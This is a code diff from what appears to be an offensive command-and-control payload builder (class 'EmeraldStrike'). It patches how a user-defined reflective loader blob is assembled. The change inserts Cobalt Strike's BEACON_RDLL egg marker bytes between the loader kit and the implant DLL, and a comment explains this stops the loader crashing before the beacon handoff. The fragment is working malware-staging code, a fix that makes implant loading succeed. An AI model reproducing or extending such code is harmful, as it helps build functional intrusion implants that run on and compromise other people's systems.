@@ -615,7 +615,10 @@ class EmeraldStrike(PayloadType):
 
             elif is_udrl:
                 kit_bin = await self._resolve_udrl_kit_bin(arch)
-                blob = kit_bin + dll_bytes
+                # CS BEACON_RDLL egg: the loader's GetAllocationInfo scans for
+                # AB CD EF x2 to find its own end; without it the scan runs off
+                # the allocation and crashes before the beacon handoff.
+                blob = kit_bin + b"\xab\xcd\xef\xab\xcd\xef" + dll_bytes
                 logger.info(
                     f"UDRL-VS blob: {len(kit_bin)} kit + {len(dll_bytes)} DLL "
                     f"= {len(blob)} bytes"
